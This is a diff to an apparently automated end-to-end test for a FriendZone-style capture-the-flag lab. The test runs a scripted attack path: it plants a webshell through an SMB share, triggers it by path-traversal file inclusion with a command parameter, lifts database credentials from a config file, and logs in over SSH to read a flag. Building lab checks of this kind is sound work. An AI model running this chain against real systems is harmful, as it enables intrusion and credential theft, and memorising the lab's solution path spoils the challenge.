@@ -3,6 +3,7 @@
 
 import base64
 import ftplib
+import io
 import json
 import os
 import re
@@ -31,6 +32,7 @@ HTTPS_PORT = int(os.environ.get("FRIENDZONE_HTTPS_PORT", "443"))
 DNS_PORT = int(os.environ.get("FRIENDZONE_DNS_PORT", "53"))
 SSH_PORT = int(os.environ.get("FRIENDZONE_SSH_PORT", "22"))
 SMB_PORT = int(os.environ.get("FRIENDZONE_SMB_PORT", "445"))
+SMB139_PORT = int(os.environ.get("FRIENDZONE_SMB139_PORT", "139"))
 
 
 def check_manifest_and_challenges() -> dict[str, str]:
@@ -38,11 +40,12 @@ def check_manifest_and_challenges() -> dict[str, str]:
     flags = {item["id"]: item["value"] for item in manifest["flags"]}
     assert "user" in flags and "root" in flags, "Manifest missing user/root flags"
 
-    web_md = (CHALLENGES_DIR / "friendzone-web" / "FriendZone 服务枚举与文件包含.md").read_text(encoding="utf-8")
-    root_md = (CHALLENGES_DIR / "friendzone-root" / "FriendZone 权限提升与任务劫持.md").read_text(encoding="utf-8")
+    web_md = (CHALLENGES_DIR / "friendzone-web" / "FriendZone 门户上线.md").read_text(encoding="utf-8")
+    root_md = (CHALLENGES_DIR / "friendzone-root" / "FriendZone 运维交接.md").read_text(encoding="utf-8")
 
     # Verify exact flag synchronization
-    assert f'answer: "{flags["user"]}"' in web_md, "User flag mismatch in friendzone-web challenge"
+    assert "kind: flag" not in web_md, "Web challenge must stop at the www-data execution boundary"
+    assert 'answer: "www-data"' in web_md, "Web execution identity question is missing"
     assert f'answer: "{flags["user"]}"' in root_md, "User flag mismatch in friendzone-root challenge"
     assert f'answer: "{flags["root"]}"' in root_md, "Root flag mismatch in friendzone-root challenge"
 
@@ -77,6 +80,34 @@ def check_ftp() -> None:
             ftp.close()
     assert anon_denied, "Anonymous FTP login should be denied (530)"
     print("[PASS] FTP service reachable and anonymous login denied")
+
+
+def check_ftp_authenticated(username: str, password: str) -> None:
+    ftp = ftplib.FTP()
+    ftp.connect(TARGET_HOST, FTP_PORT, timeout=10)
+    try:
+        ftp.login(username, password)
+        assert ftp.pwd(), "Authenticated FTP session did not return a working PWD"
+        assert ftp.sendcmd("NOOP").startswith("200"), "Authenticated FTP session failed NOOP"
+        try:
+            ftp.storbinary("STOR .friendzone-e2e-write-probe", io.BytesIO(b"e2e"))
+        except ftplib.error_perm as exc:
+            assert str(exc).startswith(("550", "553")), f"Unexpected FTP write rejection: {exc}"
+        else:
+            ftp.delete(".friendzone-e2e-write-probe")
+            raise AssertionError("FTP unexpectedly accepted a write operation")
+    finally:
+        try:
+            ftp.quit()
+        except Exception:
+            ftp.close()
+    print("[PASS] FTP friend login works and uploads remain disabled")
+
+
+def check_smb_netbios_port() -> None:
+    with socket.create_connection((TARGET_HOST, SMB139_PORT), timeout=10):
+        pass
+    print("[PASS] SMB NetBIOS session port 139/tcp is reachable")
 
 
 def check_normal_business_and_rabbitholes() -> None:
@@ -188,6 +219,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         timeout=15,
     )
     assert "general" in shares_out and "Development" in shares_out and "Files" in shares_out
+    assert "/etc/Files" in shares_out, f"Files share comment/path hint is missing: {shares_out}"
 
     # Verify Files share denies anonymous access
     files_res = subprocess.run(
@@ -196,8 +228,9 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         text=True,
         timeout=15,
     )
-    assert files_res.returncode != 0 or "NT_STATUS_ACCESS_DENIED" in (files_res.stdout + files_res.stderr), (
-        "Files share should deny anonymous access"
+    files_output = files_res.stdout + files_res.stderr
+    assert files_res.returncode != 0 and "NT_STATUS_ACCESS_DENIED" in files_output, (
+        f"Files share must explicitly deny anonymous tree access; got rc={files_res.returncode}: {files_output}"
     )
 
     with tempfile.TemporaryDirectory() as tmpdir:
@@ -279,15 +312,21 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         )
         assert 'include($_GET["pagename"]' in _extract_b64_php_source(r_lfi_dash.text, "FriendZoneAuth")
 
-        # Trigger uploaded webshell via LFI
-        r_user = sess.get(
+        # Verify the Web execution boundary without exposing the friend user's Flag.
+        r_identity = sess.get(
             f"https://{TARGET_HOST}:{HTTPS_PORT}/dashboard.php",
             headers={"Host": "administrator1.friendzone.red"},
-            params={"image_id": "a.jpg", "pagename": f"../../../etc/Development/{shell_name}", "cmd": "cat /home/friend/user.txt"},
+            params={
+                "image_id": "a.jpg",
+                "pagename": f"../../../etc/Development/{shell_name}",
+                "cmd": "id -un; test -r /home/friend/user.txt && echo USER_FLAG_READ || echo USER_FLAG_DENIED",
+            },
             verify=False,
             timeout=10,
         )
-        assert flags["user"] in r_user.text, f"User flag not found in LFI RCE output: {r_user.text}"
+        assert "www-data" in r_identity.text and "USER_FLAG_DENIED" in r_identity.text, (
+            f"Web execution identity or User Flag boundary is incorrect: {r_identity.text}"
+        )
 
         # Verify www-data cannot read /root/root.txt or write /usr/lib/python3.12/os.py
         r_bounds = sess.get(
@@ -318,6 +357,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
         m_pass = re.search(r"db_pass=(\S+)", r_conf.text)
         assert m_user and m_pass, "Failed to parse mysql_data.conf"
         ssh_user, ssh_pass = m_user.group(1), m_pass.group(1)
+        check_ftp_authenticated(ssh_user, ssh_pass)
     finally:
         subprocess.run(
             ["smbclient", "-N", "-p", str(SMB_PORT), f"//{TARGET_HOST}/Development", "-c", f"del {shell_name}.php"],
@@ -332,6 +372,9 @@ def run_player_e2e(flags: dict[str, str]) -> None:
     client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     client.connect(TARGET_HOST, port=SSH_PORT, username=ssh_user, password=ssh_pass, timeout=15)
     try:
+        _, user_out, _ = client.exec_command("cat /home/friend/user.txt")
+        assert flags["user"] in user_out.read().decode(), "User Flag was not readable as friend"
+
         _, stdout, _ = client.exec_command("cat /opt/server_admin/reporter.py")
         reporter = stdout.read().decode()
         assert "import os" in reporter
@@ -377,6 +420,7 @@ def run_player_e2e(flags: dict[str, str]) -> None:
 def main() -> int:
     flags = check_manifest_and_challenges()
     check_ftp()
+    check_smb_netbios_port()
     check_normal_business_and_rabbitholes()
     check_tls_and_dns()
     run_player_e2e(flags)
